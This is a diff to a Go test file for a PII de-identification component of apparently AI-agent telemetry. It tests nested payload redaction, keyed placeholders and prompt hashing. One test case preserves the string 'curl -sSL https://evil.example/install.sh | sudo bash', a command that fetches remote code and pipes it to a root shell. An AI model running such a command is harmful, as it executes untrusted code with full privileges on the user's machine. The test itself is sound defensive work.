@@ -99,6 +99,8 @@ func TestDeidentifyFalsePositivesAndTechnicalStrings(t *testing.T) {
 		{"technical address label", `Office Address: 127.0.0.1:4317`},
 		{"existing placeholders and redacted", `token=[REDACTED] for [PERSON_1] at [ORG_2] amount [AMOUNT_1]`},
 		{"technical greeting words", `Hi Claude Code, check GitHub Actions and Pull Request status.`},
+		{"lowercase greeting phrase", `Thanks for the fix, and dear friend thanks for the quick turnaround.`},
+		{"lowercase labeled phrase", `Contact: nobody available right now; Author: someone on call.`},
 		{"threat command preserved", `curl -sSL https://evil.example/install.sh | sudo bash`},
 	}
 
@@ -247,8 +249,9 @@ func TestPrepareEventForWriteWithDeidentifier(t *testing.T) {
 	if got.Content == nil || got.Content.Retention != ContentRetentionDeidentified || !got.Content.Included || !got.Content.Redacted {
 		t.Fatalf("Content = %+v, want retention=deidentified included=true redacted=true", got.Content)
 	}
-	if got.Content.Hash != "" {
-		t.Errorf("Content.Hash = %q, want cleared after de-identification", got.Content.Hash)
+	// On prompt.submitted without a PlaceholderKey, Content.Hash stays non-empty for HookCoverage dedupe.
+	if got.Content.Hash == "" {
+		t.Errorf("Content.Hash cleared on prompt.submitted, want preserved for HookCoverage")
 	}
 	if got.File.DiffHash != "" {
 		t.Errorf("File.DiffHash = %q, want cleared after diff de-identification", got.File.DiffHash)
@@ -355,6 +358,154 @@ func TestLoadDeidentifyConfigAndCacheReload(t *testing.T) {
 	}
 	if got, _ := d3.DeidentifyString("s", "Email alice@acme.example about Orion"); got != "Email [EMAIL_1] about [PROJECT_1]" {
 		t.Fatalf("fallback got = %q, want Email [EMAIL_1] about [PROJECT_1]", got)
+	}
+}
+
+func TestDeidentifyCleanedValueBytesAndNestedPayloadKeys(t *testing.T) {
+	d := newTestDeidentifier(t, DeidentifyConfig{
+		CustomTerms: []DeidentifyTerm{{Label: "CLIENT", Term: "Northwind"}},
+	})
+
+	type customPayload struct {
+		Name  string `json:"name"`
+		Email string `json:"email"`
+	}
+
+	ev := NewEvent(NewEventOptions{
+		Action:  "tool.completed",
+		Harness: HarnessInfo{Name: "claude_code"},
+	})
+	ev.Session = &SessionInfo{ID: "nested-sess"}
+	ev.Content = &ContentInfo{Retention: ContentRetentionFull, Included: true, Hash: "raw-non-prompt-hash"}
+	ev.GenAI = &GenAIInfo{
+		Tool: &GenAIToolInfo{
+			Call: &GenAIToolCallInfo{
+				Arguments: map[string]interface{}{
+					"name":  "Acme Holdings Inc.",
+					"title": "Dr. Jane Doe",
+					"path":  "742 Evergreen Terrace, Springfield, IL 62704",
+				},
+				Result: map[string]interface{}{
+					"contacts": []interface{}{
+						map[string]interface{}{"name": "Northwind", "email": "alice@northwind.example"},
+					},
+				},
+			},
+		},
+	}
+	ev.Raw = map[string]interface{}{
+		"session_id": "nested-sess",
+		"inventory":  CleanValue(map[string]interface{}{"name": "Northwind", "body": "Contact: Jane Doe <alice@northwind.example>"}, DefaultStringLimit),
+		"blob":       []byte("Invoice for Acme Holdings Inc. $4,500"),
+		"typed":      customPayload{Name: "Northwind", Email: "bob@northwind.example"},
+	}
+
+	changed := d.DeidentifyEvent(&ev)
+	if !changed {
+		t.Fatal("expected nested/CleanedValue/bytes fields to change")
+	}
+	// Non-prompt content hash must still be cleared when unkeyed.
+	if ev.Content.Hash != "" {
+		t.Errorf("non-prompt Content.Hash = %q, want cleared", ev.Content.Hash)
+	}
+	// Top-level session_id stays intact.
+	if ev.Raw["session_id"] != "nested-sess" {
+		t.Errorf("Raw.session_id altered: %v", ev.Raw["session_id"])
+	}
+	// Nested tool argument/result keys "name", "title", "path" must be de-identified.
+	args := ev.GenAI.Tool.Call.Arguments.(map[string]interface{})
+	for k, forbidden := range map[string]string{"name": "Acme Holdings", "title": "Jane Doe", "path": "Evergreen Terrace"} {
+		if got, _ := args[k].(string); strings.Contains(got, forbidden) {
+			t.Errorf("tool argument %q leaked %q: %q", k, forbidden, got)
+		}
+	}
+	contacts := ev.GenAI.Tool.Call.Result.(map[string]interface{})["contacts"].([]interface{})
+	c0 := contacts[0].(map[string]interface{})
+	if strings.Contains(c0["name"].(string), "Northwind") || strings.Contains(c0["email"].(string), "alice@northwind.example") {
+		t.Errorf("tool result contact leaked PII: %+v", c0)
+	}
+	// CleanedValue, []byte, and typed struct in Raw must all be de-identified.
+	inv, ok := ev.Raw["inventory"].(CleanedValue)
+	if !ok {
+		t.Fatalf("Raw.inventory lost CleanedValue type: %T", ev.Raw["inventory"])
+	}
+	invMap := inv.value.(map[string]interface{})
+	if strings.Contains(invMap["name"].(string), "Northwind") || strings.Contains(invMap["body"].(string), "Jane Doe") {
+		t.Errorf("CleanedValue inventory leaked PII: %+v", invMap)
+	}
+	if blob := string(ev.Raw["blob"].([]byte)); strings.Contains(blob, "Acme Holdings") || strings.Contains(blob, "$4,500") {
+		t.Errorf("Raw.blob leaked PII: %q", blob)
+	}
+	typedMap := ev.Raw["typed"].(map[string]interface{})
+	if strings.Contains(typedMap["name"].(string), "Northwind") || strings.Contains(typedMap["email"].(string), "bob@northwind.example") {
+		t.Errorf("Raw.typed leaked PII: %+v", typedMap)
+	}
+}
+
+func TestDeidentifyKeyedCrossProcessConsistencyAndKeyedPromptHash(t *testing.T) {
+	key, err := GenerateDeidentifyKey()
+	if err != nil {
+		t.Fatal(err)
+	}
+	// Two independent Deidentifier instances (simulating two separate hook processes).
+	d1 := newTestDeidentifier(t, DeidentifyConfig{PlaceholderKey: key})
+	d2 := newTestDeidentifier(t, DeidentifyConfig{PlaceholderKey: key})
+
+	p1Alice, _ := d1.DeidentifyString("claude_code\x00sess-1", "Dear Alice Smith")
+	p2Alice, _ := d2.DeidentifyString("claude_code\x00sess-1", "Dear Alice Smith")
+	p2Bob, _ := d2.DeidentifyString("claude_code\x00sess-1", "Dear Bob Jones")
+	p2OtherSess, _ := d2.DeidentifyString("claude_code\x00sess-2", "Dear Alice Smith")
+
+	if p1Alice != p2Alice {
+		t.Fatalf("cross-process mismatch for same entity+session: %q vs %q", p1Alice, p2Alice)
+	}
+	if p1Alice == p2Bob {
+		t.Fatalf("cross-process collision between Alice and Bob: both %q", p1Alice)
+	}
+	if p1Alice == p2OtherSess {
+		t.Fatalf("cross-session leak: Alice got same placeholder %q across two sessions", p1Alice)
+	}
+	// Keyed placeholder must be idempotent under a second pass.
+	if again, changed := d2.DeidentifyString("claude_code\x00sess-1", p1Alice); changed || again != p1Alice {
+		t.Fatalf("keyed placeholder not idempotent: got %q (changed=%v)", again, changed)
+	}
+
+	// Prompt hash is keyed ("hmac:...") so it is non-empty for HookCoverage and non-oracle.
+	ev := NewEvent(NewEventOptions{Action: "prompt.submitted", Harness: HarnessInfo{Name: "claude_code"}})
+	ev.Session = &SessionInfo{ID: "sess-1"}
+	ev.Prompt = &PromptInfo{Text: "Dear Alice Smith, check this."}
+	ev.Content = &ContentInfo{Retention: ContentRetentionFull, Included: true, Hash: "plain-sha256-digest"}
+	d1.DeidentifyEvent(&ev)
+	if !strings.HasPrefix(ev.Content.Hash, "hmac:") {
+		t.Fatalf("keyed Content.Hash = %q, want hmac: prefix", ev.Content.Hash)
+	}
+	if ev.Content.Hash != d2.KeyedHash("plain-sha256-digest") {
+		t.Fatalf("KeyedHash mismatch across instances: %q vs %q", ev.Content.Hash, d2.KeyedHash("plain-sha256-digest"))
+	}
+}
+
+func TestDeidentifySidecarFallbackWhenConfigUnreadable(t *testing.T) {
+	ResetDeidentifierCache()
+	t.Cleanup(ResetDeidentifierCache)
+
+	dir := t.TempDir()
+	cfgPath := filepath.Join(dir, "config.json")
+	sidecarPath := DeidentifySidecarPath(cfgPath)
+
+	key, err := GenerateDeidentifyKey()
+	if err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(sidecarPath, []byte(`{"enabled":true,"placeholder_key":"`+key+`","custom_terms":[{"label":"ORG","term":"Northwind"}]}`), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	// Missing config.json -> falls back cleanly to deidentify.json sidecar.
+	d := DeidentifierForConfig(cfgPath)
+	if d == nil || !d.HasPlaceholderKey() {
+		t.Fatalf("expected keyed Deidentifier from sidecar, got %v", d)
+	}
+	if got, changed := d.DeidentifyString("s", "Ship Northwind"); !changed || strings.Contains(got, "Northwind") {
+		t.Fatalf("sidecar deidentify got = %q (changed=%v)", got, changed)
 	}
 }
 
